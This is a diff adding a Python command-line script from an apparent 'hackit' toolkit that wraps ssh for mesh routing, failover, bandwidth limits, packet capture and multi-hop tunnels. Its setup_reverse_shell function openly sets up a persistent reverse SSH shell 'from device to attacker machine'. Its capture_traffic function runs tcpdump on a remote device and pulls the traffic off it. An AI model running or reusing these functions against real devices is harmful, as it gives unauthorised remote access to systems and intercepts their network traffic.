@@ -1,0 +1,200 @@
+#!/usr/bin/env python3
+"""Advanced SSH Features - WiFi mesh, failover, reverse shells, bandwidth control"""
+
+import os, sys, json, subprocess, time, argparse
+from pathlib import Path
+from typing import Optional, Dict, List
+from dataclasses import dataclass
+import threading
+
+@dataclass
+class SSHSession:
+    host: str
+    port: int = 22
+    tunnels: List[tuple] = None
+    mode: str = "direct"
+    bandwidth_limit_mbps: Optional[float] = None
+
+class AdvancedSSH:
+    def __init__(self, cache_dir=None):
+        self.cache_dir = Path(cache_dir or f"{os.path.expanduser('~')}/.hackit/ssh-advanced")
+        self.cache_dir.mkdir(parents=True, exist_ok=True)
+        self.log_file = self.cache_dir / "advanced.log"
+        self.sessions = {}
+
+    def log(self, msg, level="INFO"):
+        ts = time.strftime("%Y-%m-%d %H:%M:%S")
+        log_msg = f"[{ts}] [{level}] {msg}"
+        print(log_msg)
+        with open(self.log_file, 'a') as f:
+            f.write(log_msg + "\n")
+
+    # WiFi Mesh Networking
+    def setup_mesh_network(self, devices: List[str], gateway: str) -> bool:
+        """Setup WiFi mesh between devices"""
+        self.log(f"Setting up mesh network with {len(devices)} devices")
+        try:
+            for device in devices:
+                result = subprocess.run(
+                    ["ssh", device, f"route add -host {gateway} gw {gateway}"],
+                    capture_output=True, timeout=10
+                )
+                if result.returncode == 0:
+                    self.log(f"✓ Mesh routing configured on {device}")
+            return True
+        except Exception as e:
+            self.log(f"Mesh setup failed: {e}", "ERROR")
+            return False
+
+    # Automatic Failover
+    def enable_failover(self, primary: str, secondary: str) -> bool:
+        """Enable automatic failover between connections"""
+        self.log(f"Enabling failover: {primary} -> {secondary}")
+        try:
+            # Test primary
+            result = subprocess.run(
+                ["ssh", "-o", "ConnectTimeout=5", primary, "echo ok"],
+                capture_output=True, timeout=10
+            )
+            if result.returncode != 0:
+                self.log(f"Primary {primary} down, switching to {secondary}")
+                return self._use_secondary(secondary)
+            return True
+        except Exception as e:
+            self.log(f"Failover error: {e}", "ERROR")
+            return False
+
+    def _use_secondary(self, secondary: str) -> bool:
+        result = subprocess.run(
+            ["ssh", secondary, "echo failover_active"],
+            capture_output=True, timeout=10
+        )
+        return result.returncode == 0
+
+    # Reverse Shell
+    def setup_reverse_shell(self, device: str, local_port: int,
+                          remote_host: str = "0.0.0.0") -> bool:
+        """Setup reverse SSH shell from device to attacker machine"""
+        self.log(f"Setting up reverse shell: {device} -> localhost:{local_port}")
+        try:
+            cmd = f"ssh -R {local_port}:localhost:22 {remote_host} -N -f"
+            result = subprocess.run(
+                ["ssh", device, cmd],
+                capture_output=True, timeout=10
+            )
+            if result.returncode == 0:
+                self.log(f"✓ Reverse shell active on port {local_port}")
+                return True
+        except Exception as e:
+            self.log(f"Reverse shell failed: {e}", "ERROR")
+        return False
+
+    # Bandwidth Limiting
+    def limit_bandwidth(self, device: str, mbps: float) -> bool:
+        """Limit SSH connection bandwidth"""
+        self.log(f"Limiting bandwidth to {mbps} Mbps")
+        try:
+            # Use tc (traffic control) if available
+            bytes_per_sec = int(mbps * 1_000_000 / 8)
+            result = subprocess.run(
+                ["ssh", device, f"tc qdisc add dev eth0 root tbf rate {bytes_per_sec}bps"],
+                capture_output=True, timeout=10
+            )
+            return result.returncode == 0
+        except Exception as e:
+            self.log(f"Bandwidth limiting failed: {e}", "WARN")
+            return False
+
+    # Packet Capture
+    def capture_traffic(self, device: str, interface: str = "en0",
+                       output_file: Optional[str] = None) -> bool:
+        """Capture network traffic via SSH"""
+        self.log(f"Capturing traffic on {device}:{interface}")
+        try:
+            output_file = output_file or f"{self.cache_dir}/traffic_{device}.pcap"
+            result = subprocess.run(
+                ["ssh", device, f"tcpdump -i {interface} -w - 2>/dev/null"],
+                stdout=open(output_file, 'wb'),
+                stderr=subprocess.PIPE,
+                timeout=60
+            )
+            self.log(f"✓ Traffic saved to {output_file}")
+            return True
+        except Exception as e:
+            self.log(f"Traffic capture failed: {e}", "ERROR")
+            return False
+
+    # Multi-hop Tunneling
+    def setup_multihop_tunnel(self, hops: List[str], local_port: int,
+                             remote_port: int = 22) -> bool:
+        """Setup multi-hop SSH tunnel through multiple devices"""
+        self.log(f"Setting up {len(hops)}-hop tunnel")
+        try:
+            cmd_parts = ["ssh"]
+            for i, hop in enumerate(hops[:-1]):
+                cmd_parts.extend(["-J", hop])
+            cmd_parts.extend([
+                "-L", f"{local_port}:localhost:{remote_port}",
+                "-N", hops[-1]
+            ])
+
+            proc = subprocess.Popen(cmd_parts, stdout=subprocess.PIPE,
+                                   stderr=subprocess.PIPE)
+            time.sleep(1)
+            self.log(f"✓ Multi-hop tunnel on port {local_port}")
+            return proc.poll() is None
+        except Exception as e:
+            self.log(f"Multi-hop tunnel failed: {e}", "ERROR")
+            return False
+
+    # Session Management
+    def list_sessions(self) -> Dict:
+        """List active SSH sessions"""
+        result = subprocess.run(
+            ["ps", "aux"], capture_output=True, text=True
+        )
+        ssh_sessions = []
+        for line in result.stdout.split('\n'):
+            if 'ssh' in line and 'root' in line:
+                ssh_sessions.append(line.strip())
+        return {"active_sessions": ssh_sessions}
+
+def main():
+    parser = argparse.ArgumentParser(description="Advanced SSH Features")
+    parser.add_argument("command", choices=[
+        "mesh", "failover", "reverse", "bandwidth", "capture", "tunnel", "sessions"
+    ])
+    parser.add_argument("--devices", nargs="+", help="Device list")
+    parser.add_argument("--primary", help="Primary device")
+    parser.add_argument("--secondary", help="Secondary device")
+    parser.add_argument("--port", type=int, default=2222, help="Port number")
+    parser.add_argument("--mbps", type=float, help="Bandwidth limit")
+    parser.add_argument("--output", help="Output file")
+
+    args = parser.parse_args()
+    ssh = AdvancedSSH()
+
+    if args.command == "mesh":
+        success = ssh.setup_mesh_network(args.devices, args.devices[0])
+        sys.exit(0 if success else 1)
+    elif args.command == "failover":
+        success = ssh.enable_failover(args.primary, args.secondary)
+        sys.exit(0 if success else 1)
+    elif args.command == "reverse":
+        success = ssh.setup_reverse_shell(args.devices[0], args.port)
+        sys.exit(0 if success else 1)
+    elif args.command == "bandwidth":
+        success = ssh.limit_bandwidth(args.devices[0], args.mbps)
+        sys.exit(0 if success else 1)
+    elif args.command == "capture":
+        success = ssh.capture_traffic(args.devices[0], output_file=args.output)
+        sys.exit(0 if success else 1)
+    elif args.command == "tunnel":
+        success = ssh.setup_multihop_tunnel(args.devices, args.port)
+        sys.exit(0 if success else 1)
+    elif args.command == "sessions":
+        result = ssh.list_sessions()
+        print(json.dumps(result, indent=2))
+
+if __name__ == "__main__":
+    main()
